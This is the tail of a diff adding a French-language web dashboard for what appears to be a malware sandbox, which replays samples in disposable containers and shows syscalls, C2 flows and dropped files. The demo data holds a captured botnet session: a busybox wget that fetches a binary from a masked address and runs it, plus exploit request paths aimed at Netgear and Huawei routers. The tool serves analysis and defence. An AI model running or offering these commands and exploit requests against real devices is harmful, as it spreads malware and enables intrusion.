+      r.title=T("banc.a.titre","{flux} flux · {octets} · {dest} destinations",{flux:nb(g.flux),octets:octets(g.octets),dest:nb(g.destinations)});
+      add(r,add(h('div','t'),h('span','mono',g.signature),h('span','mono',g.proto+'/'+g.port+' · '+nb(g.flux))),b);at.appendChild(r);});
+    if(!c2.length)at.appendChild(h('div','vide',ETAT.sel?T("banc.a.vide","Aucun flux de commande reçu par le puits."):'—'));
+    var po=vide(el('ports')),cg=(a.contacts_groupes||[]).slice().sort(function(x,y){return y.destinations-x.destinations;}).slice(0,8),mx=0;
+    cg.forEach(function(g){if(g.destinations>mx)mx=g.destinations;});
+    el('cInfo').textContent=ETAT.sel&&!ETAT.direct?T("banc.c.info","{n} contacts",{n:nb(a.contacts_total)}):(ETAT.direct?T("banc.c.direct","après le passage (capture)"):'');
+    cg.forEach(function(g){var d=h('div'),i=h('i');i.style.height=Math.max(4,mx?g.destinations/mx*96:4)+'px';d.title=T("banc.c.titre","{proto}/{port} : {dest} destinations, {paquets} paquets",{proto:g.proto,port:g.port,dest:nb(g.destinations),paquets:nb(g.paquets)});
+      add(d,h('span',null,nb(g.destinations)),i,h('span','mono',g.port));po.appendChild(d);});
+    if(!cg.length)po.appendChild(h('div','vide',ETAT.sel&&!ETAT.direct?T("banc.c.vide","Aucun contact capturé."):'—'));
+    var fi=vide(el('fichiers')),F=a.fichiers||[];
+    if(ETAT.sel&&!ETAT.direct){fi.appendChild(document.createTextNode(T("banc.f.deposes","Fichiers déposés : ")));
+      if(!F.length)fi.appendChild(document.createTextNode(T("banc.f.aucun","aucun")));
+      F.slice(0,8).forEach(function(f,i){if(i)fi.appendChild(document.createTextNode(' · '));fi.appendChild(h('span','mono',f.chemin));fi.appendChild(document.createTextNode(' ('+octets(f.taille)+')'));});
+      if(F.length>8)fi.appendChild(document.createTextNode(T("banc.f.plus"," · et {n} autres",{n:nb(F.length-8)})));}
+    var is=el('issue');is.textContent=ETAT.sel&&!ETAT.direct&&a.id?T("banc.issue","Durée {d} s · {e} · sortie {s} · strace {st}",{d:nb(a.duree),e:a.erreur?T("banc.issue.erreur","erreur {x}",{x:a.erreur}):a.echeance?T("banc.issue.echeance","arrêté à l'échéance"):T("banc.issue.code","code {c}",{c:a.code_sortie==null?'—':a.code_sortie}),s:octets(a.sortie&&a.sortie.octets),st:octets(a.strace&&a.strace.octets)}):'';
+    el('dZip').disabled=!(a.zip)||DEMO;el('dPcap').disabled=!a.pcap||!!ETAT.direct||DEMO;el('dAnalyse').disabled=!a.id||DEMO;
+  }
+
+  // ---------- sélection, direct ----------
+  function remiseFlux(){ETAT.st={off:0,texte:'',taille:null};ETAT.so={off:0,texte:''};ETAT.c2=null;}
+  function choisir(id){arreter();ETAT.sel=id;ETAT.etape=0;ETAT.analyse=null;remiseFlux();
+    ETAT.direct=!!(ETAT.enCours&&ETAT.enCours.id===id);liste();entete();
+    if(DEMO){ETAT.analyse=DEMO_ANALYSE[id]||null;if(ETAT.analyse){ETAT.st.texte=DEMO_STRACE;ETAT.st.off=ETAT.st.taille=DEMO_STRACE.length;}rendreLecteur();groupes();return;}
+    lire('passages/'+id+'/analyse').then(function(a){if(ETAT.sel!==id)return;if(a&&!a.__statut)ETAT.analyse=a;groupes();rendreLecteur();
+      return suite(id);});
+    rendreLecteur();groupes();}
+  function entete(){
+    var p=(ETAT.liste||[]).filter(function(x){return x.id===ETAT.sel;})[0]||(ETAT.enCours&&ETAT.enCours.id===ETAT.sel?ETAT.enCours:null);
+    if(!p){el('lTitre').textContent=T("banc.l.choisir","Choisir un passage");el('lDetail').textContent='';el('pDirect').hidden=true;return;}
+    el('lTitre').textContent=(ETAT.direct?T("banc.l.direct","Rejeu en direct — "):T("banc.l.rejeu","Rejeu — "))+titrePassage(p);
+    el('lDetail').textContent=T("banc.l.detail","passage {id} · {type} · {arch} · LXC jetable, puits 10.101.0.1",{id:p.id,type:p.type==='session'?T("banc.type.session","session"):T("banc.type.echantillon","échantillon"),arch:p.decor||p.arch||'?'});
+    chrono();}
+  function chrono(){var d=el('pDirect');if(!ETAT.direct||!ETAT.enCours){d.hidden=true;return;}
+    var ec=ETAT.enCours.ecoule_s+(Date.now()-ETAT.enCours._recu)/1000;
+    d.hidden=false;d.textContent=T("banc.direct","● EN DIRECT {e} / {d}",{e:mmss(ec),d:mmss(ETAT.enCours.duree)});
+    d.title=T("banc.direct.titre","Temps écoulé depuis le début du passage, par rapport à l'échéance du banc (les démons vivent jusqu'à elle).");}
+  // Suite bornée : la page relit depuis son décalage, l'API ne sert que des lignes complètes, adresses masquées.
+  function suite(id){
+    if(ETAT.attente||DEMO)return Promise.resolve();ETAT.attente=true;
+    return lire('passages/'+id+'/direct?strace='+ETAT.st.off+'&sortie='+ETAT.so.off).then(function(j){ETAT.attente=false;
+      if(!j||j.__statut||ETAT.sel!==id)return;
+      ETAT.st.off=j.strace.suivant;ETAT.st.taille=j.strace.taille;ETAT.so.off=j.sortie.suivant;
+      ETAT.st.texte+=j.strace.texte;if(ETAT.direct&&ETAT.st.texte.length>STRACE_DOM)ETAT.st.texte=ETAT.st.texte.slice(-STRACE_DOM);
+      ETAT.so.texte=(ETAT.so.texte+j.sortie.texte).slice(-65536);
+      if(ETAT.direct)ETAT.c2={groupes:j.c2_groupes||[],total:j.c2_total};
+      if(ETAT.direct&&j.fini&&!j.en_cours){ETAT.direct=false;ETAT.enCours=null;charger();choisir(id);return;}
+      rendreLecteur();groupes();}).catch(function(){ETAT.attente=false;});}
+  el('bSuite').addEventListener('click',function(){if(ETAT.sel)suite(ETAT.sel);});
+
+  // ---------- téléchargements (jeton porté par fetch, puis fichier local) ----------
+  function telecharger(chemin,nom){
+    fetch(API+chemin,{headers:entetes(),credentials:'same-origin',cache:'no-store'}).then(function(r){
+      if(r.status===401||r.status===403){erreur(T("banc.d.refus","Réservé à l'administrateur."));return null;}
+      if(!r.ok){erreur(T("banc.d.echec","Téléchargement impossible ({s}).",{s:r.status}));return null;}return r.blob();
+    }).then(function(b){if(!b)return;var u=URL.createObjectURL(b),a=document.createElement('a');a.href=u;a.download=nom;document.body.appendChild(a);a.click();a.remove();setTimeout(function(){URL.revokeObjectURL(u);},4000);})
+      .catch(function(){erreur(T("banc.d.injoignable","API du banc injoignable."));});}
+  el('dZip').addEventListener('click',function(){if(ETAT.sel)telecharger('passages/'+ETAT.sel+'.zip','passage-'+ETAT.sel+'.zip');});
+  el('dPcap').addEventListener('click',function(){if(ETAT.sel)telecharger('passages/'+ETAT.sel+'/flux.pcap','flux-'+ETAT.sel+'.pcap');});
+  el('dAnalyse').addEventListener('click',function(){if(ETAT.sel)telecharger('passages/'+ETAT.sel+'/analyse','analyse-'+ETAT.sel+'.json');});
+
+  // ---------- geste : tour de file (administrateur), confirmé dans la page ----------
+  el('bPasser').addEventListener('click',function(){if(DEMO){erreur(T("banc.demo.geste","Démonstration : aucun geste envoyé."));return;}el('confirmation').hidden=false;el('confOui').focus();hauteur();});
+  el('confNon').addEventListener('click',function(){el('confirmation').hidden=true;hauteur();});
+  el('confOui').addEventListener('click',function(){el('confirmation').hidden=true;var x=entetes();x['X-SBX-Geste']='1';
+    fetch(API+'passer',{method:'POST',headers:x,credentials:'same-origin'}).then(function(r){
+      if(r.status===401||r.status===403){erreur(T("banc.d.refus","Réservé à l'administrateur."));return;}
+      if(!r.ok){erreur(T("banc.passer.echec","Demande refusée ({s}).",{s:r.status}));return;}
+      erreur('');el('pEtat').textContent=T("banc.passer.ok","Tour demandé");}).catch(function(){erreur(T("banc.d.injoignable","API du banc injoignable."));});});
+
+  // ---------- démonstration ----------
+  var DEMO_STRACE='17 openat(AT_FDCWD,"/tmp/.rejeu/1.out",O_WRONLY|O_CREAT|O_TRUNC,0666) = 3\n17 dup2(3,1) = 1\n'+
+    '17 openat(AT_FDCWD,"/tmp/.rejeu/2.out",O_WRONLY|O_CREAT|O_TRUNC,0666) = 3\n17 socket(AF_INET,SOCK_STREAM,IPPROTO_TCP) = 4\n17 connect(4,{sin_port=htons(80),sin_addr=<ip>}) = 0\n'+
+    '17 openat(AT_FDCWD,"/tmp/.rejeu/3.out",O_WRONLY|O_CREAT|O_TRUNC,0666) = 3\n17 execve("/tmp/i",{"./i","telnet.arm",NULL}) = 0\n19 fork() = 20\n';
+  var DEMO_ANALYSE={'20261208110009-6876f816':{id:'20261208110009-6876f816',duree:90,echeance:true,code_sortie:null,erreur:null,contacts_total:2587,c2_total:1852,pcap:true,zip:true,
+    sortie:{octets:44,apercu:'[demon] bind <ip>:33445'},strace:{octets:1048576},
+    c2_groupes:[{proto:'tcp',port:8080,signature:'GET /setup.cgi?next_file=netgear.cfg&todo=syscmd',flux:210,octets:52000,destinations:180},{proto:'tcp',port:49152,signature:'POST /soap.cgi?service=WANIPConn1',flux:205,octets:61000,destinations:170},{proto:'tcp',port:37215,signature:'POST /ctrlt/DeviceUpgrade_1',flux:190,octets:70000,destinations:160}],
+    contacts_groupes:[{proto:'tcp',port:80,destinations:698,paquets:1400},{proto:'tcp',port:8080,destinations:573,paquets:1100},{proto:'tcp',port:49152,destinations:206,paquets:400},{proto:'tcp',port:37215,destinations:190,paquets:380},{proto:'tcp',port:5555,destinations:180,paquets:360}],
+    fichiers:[{chemin:'/tmp/.ips',taille:0}],
+    scenario:{etapes:[{n:1,commande:'cd /tmp',code:0,jouee:true,sortie:'',strace_lignes:4},{n:2,commande:'/bin/busybox wget http://<ip>/i',code:0,jouee:true,sortie:"Connecting to <ip> (<ip>:80)\n",strace_lignes:120},{n:3,commande:'chmod 777 i; ./i telnet.arm',code:0,jouee:true,sortie:'[demon] bind <ip>:33445\n',strace_lignes:900}]}}};
+  function demo(){var t=Date.now();ETAT.liste=[];for(var i=0;i<14;i++){var d=new Date(t-i*2400000).toISOString();
+      ETAT.liste.push({id:'2026120811'+String(59-i).padStart(2,'0')+'09-'+(i?('a1b2c3'+String(10+i)).slice(0,8):'6876f816'),debut:d,fin:d,type:i%3?'session':'echantillon',arch:'arm',decor:i%3?'arm7':null,etapes:i%3?3:null,
+        sha256:'12013662abcdef',contacts_total:i===0?2587:(i%4===0?3:0),c2_total:i===0?1852:0,echeance:true,erreur:i===5?'preuve_isolement':null,rapport:true,envoye:true});}
+    ETAT.liste[0].id='20261208110009-6876f816';ETAT.liste[0].type='session';ETAT.liste[0].decor='arm7';ETAT.liste[0].etapes=3;
+    el('bDemo').hidden=false;el('pEtat').textContent=T("banc.etat.repos","Banc au repos");el('pEtat').className='pas p-vert';tuiles();liste();choisir(ETAT.liste[0].id);}
+
+  // ---------- chargement ----------
+  function charger(){
+    if(DEMO)return;
+    Promise.all([lire('passages'),lire('passages/en-cours')]).then(function(r){
+      var L=r[0],E=r[1];el('heure').textContent=heure(Date.now());
+      if(!L||L.__statut){ETAT.liste=null;tuiles();liste();if(L&&L.__statut)erreur(T("banc.err.api","API du banc indisponible ({s}).",{s:L.__statut}));return;}
+      el('bSession').hidden=true;erreur('');ETAT.liste=L.passages||[];
+      var avant=ETAT.enCours&&ETAT.enCours.id;
+      ETAT.enCours=E&&E.en_cours?E:null;if(ETAT.enCours){ETAT.enCours._recu=Date.now();ETAT.enCours.etapes=E.commandes?E.commandes.length:null;}
+      el('pEtat').textContent=ETAT.enCours?T("banc.etat.direct","● Passage en cours"):T("banc.etat.repos","Banc au repos");
+      el('pEtat').className='pas '+(ETAT.enCours?'p-rouge pouls':'p-vert');
+      tuiles();
+      if(ETAT.direct&&!ETAT.enCours&&ETAT.sel){ETAT.direct=false;choisir(ETAT.sel);return;}
+      if(ETAT.enCours&&ETAT.enCours.id!==avant&&(!ETAT.sel||ETAT.sel===avant||!ETAT.lecture))choisir(ETAT.enCours.id);
+      else{liste();if(!ETAT.sel&&ETAT.liste.length)choisir(ETAT.liste[0].id);else entete();}
+      hauteur();
+    }).catch(function(){erreur(T("banc.err.injoignable","API du banc injoignable."));});}
+  el('bRafraichir').addEventListener('click',charger);
+  window.addEventListener('resize',hauteur);if(window.ResizeObserver)new ResizeObserver(hauteur).observe(document.body);
+  Promise.resolve(window.sbxI18n&&window.sbxI18n.charger("sas-banc")).catch(function(){}).then(function(){
+    tuiles();liste();rendreLecteur();groupes();
+    if(DEMO){demo();return;}
+    charger();
+    setInterval(function(){if(!document.hidden)charger();},30000);
+    // Direct : suite toutes les 1,5 s et chrono chaque seconde, seulement pendant un passage et onglet visible.
+    setInterval(function(){if(!document.hidden&&ETAT.direct&&ETAT.sel)suite(ETAT.sel);},1500);
+    setInterval(function(){if(!document.hidden&&ETAT.direct)chrono();},1000);
+    setInterval(function(){if(!document.hidden&&(ETAT.direct||ETAT.enCours))charger();},5000);
+  });
+  window.addEventListener('sbx-langue',function(){tuiles();liste();entete();rendreLecteur();groupes();});
+})();
+</script>
+</body>
+</html>
